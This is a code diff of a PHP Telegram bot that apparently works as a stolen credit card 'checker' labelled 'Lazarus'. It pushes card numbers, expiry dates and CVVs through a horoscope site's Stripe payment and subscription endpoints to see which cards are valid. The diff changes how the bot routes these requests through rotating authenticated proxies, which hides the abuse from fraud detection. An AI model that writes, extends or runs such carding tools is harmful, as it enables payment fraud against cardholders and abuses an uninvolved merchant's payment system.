@@ -168,20 +168,19 @@ edit_message($chatId,$message_id_1,$keyboard,"<b>Checking Your Card.🟧%0AGatew
 
    
 #EMPIEZA EL PROCESO DE CHEQUEO
-function cyraxproxies()
-{
-  $poxySocks = file("proxy.txt");
-  $myproxy = rand(0,sizeof($poxySocks)- 1);
-  $poxySocks = $poxySocks[$myproxy];
-  return $poxySocks;
-}
-$poxySocks4 = cyraxproxies();
-$kio = explode(":", $poxySocks4);  
+$socks5 = socks5();
+$rotate = rotate();
 
 $ch = curl_init();
-curl_setopt($ch, CURLOPT_PROXYTYPE, CURLPROXY_HTTP);
-curl_setopt($ch, CURLOPT_PROXY, $kio[0]);
-curl_setopt($ch, CURLOPT_PROXYPORT, $kio[1]);
+if (!empty($socks5)) {
+    $proxyParts = explode(":", $socks5);
+    curl_setopt($ch, CURLOPT_PROXYTYPE, CURLPROXY_HTTP);
+    curl_setopt($ch, CURLOPT_PROXY, $proxyParts[0]);
+    curl_setopt($ch, CURLOPT_PROXYPORT, isset($proxyParts[1]) ? $proxyParts[1] : 80);
+    if (!empty($rotate)) {
+        curl_setopt($ch, CURLOPT_PROXYUSERPWD, $rotate);
+    }
+}
 curl_setopt($ch, CURLOPT_URL, 'https://everydayhoroscopes.com/payment/create-customer?stripeConfig=2');
 curl_setopt($ch, CURLOPT_POST, 1);
 $headers = array();
@@ -214,9 +213,15 @@ $idprice = trim(strip_tags(getStr($sitecreted, '"price_id":"', '"')));
 edit_message($chatId,$message_id_1,$keyboard,"<b>Checking Your Card. 🟧%0AGateway ⪼ Lazarus%0ACard ⪼ <code>$cc|$mes|$ano|$cvv</code>%0ATime ⪼ $time1<b>s</b></b>");
 #---- Re2 
 $ch = curl_init();
-curl_setopt($ch, CURLOPT_PROXYTYPE, CURLPROXY_HTTP);
-curl_setopt($ch, CURLOPT_PROXY, $kio[0]);
-curl_setopt($ch, CURLOPT_PROXYPORT, $kio[1]);
+if (!empty($socks5)) {
+    $proxyParts = explode(":", $socks5);
+    curl_setopt($ch, CURLOPT_PROXYTYPE, CURLPROXY_HTTP);
+    curl_setopt($ch, CURLOPT_PROXY, $proxyParts[0]);
+    curl_setopt($ch, CURLOPT_PROXYPORT, isset($proxyParts[1]) ? $proxyParts[1] : 80);
+    if (!empty($rotate)) {
+        curl_setopt($ch, CURLOPT_PROXYUSERPWD, $rotate);
+    }
+}
 curl_setopt($ch, CURLOPT_URL, 'https://api.stripe.com/v1/tokens');
 curl_setopt($ch, CURLOPT_POST, 1);
 $headers = array();
@@ -249,9 +254,15 @@ $timett = $time1+$time2;
 edit_message($chatId,$message_id_1,$keyboard,"<b>Checking Your Card. 🟪%0AGateway ⪼ Lazarus%0ACard ⪼ <code>$cc|$mes|$ano|$cvv</code>%0ATime ⪼ $timett<b>s</b></b>");
 #------[CURL-2]------#
 $ch = curl_init();
-curl_setopt($ch, CURLOPT_PROXYTYPE, CURLPROXY_HTTP);
-curl_setopt($ch, CURLOPT_PROXY, $kio[0]);
-curl_setopt($ch, CURLOPT_PROXYPORT, $kio[1]);
+if (!empty($socks5)) {
+    $proxyParts = explode(":", $socks5);
+    curl_setopt($ch, CURLOPT_PROXYTYPE, CURLPROXY_HTTP);
+    curl_setopt($ch, CURLOPT_PROXY, $proxyParts[0]);
+    curl_setopt($ch, CURLOPT_PROXYPORT, isset($proxyParts[1]) ? $proxyParts[1] : 80);
+    if (!empty($rotate)) {
+        curl_setopt($ch, CURLOPT_PROXYUSERPWD, $rotate);
+    }
+}
 curl_setopt($ch, CURLOPT_URL, 'https://api.stripe.com/v1/payment_methods');
 curl_setopt($ch, CURLOPT_POST, 1);
 $headers = array();
@@ -284,9 +295,15 @@ $timettt = $timett+$time2;
 edit_message($chatId,$message_id_1,$keyboard,"<b>Checking Your Card.🟫%0AGateway ⪼ Lazarus%0ACard ⪼ <code>$cc|$mes|$ano|$cvv</code>%0ATime ⪼ $timettt<b>s</b></b>");
 
 $ch = curl_init();
-curl_setopt($ch, CURLOPT_PROXYTYPE, CURLPROXY_HTTP);
-curl_setopt($ch, CURLOPT_PROXY, $kio[0]);
-curl_setopt($ch, CURLOPT_PROXYPORT, $kio[1]);
+if (!empty($socks5)) {
+    $proxyParts = explode(":", $socks5);
+    curl_setopt($ch, CURLOPT_PROXYTYPE, CURLPROXY_HTTP);
+    curl_setopt($ch, CURLOPT_PROXY, $proxyParts[0]);
+    curl_setopt($ch, CURLOPT_PROXYPORT, isset($proxyParts[1]) ? $proxyParts[1] : 80);
+    if (!empty($rotate)) {
+        curl_setopt($ch, CURLOPT_PROXYUSERPWD, $rotate);
+    }
+}
 curl_setopt($ch, CURLOPT_URL, 'https://everydayhoroscopes.com/payment/create-subscription?stripeConfig=2');
 curl_setopt($ch, CURLOPT_POST, 1);
 $headers = array();
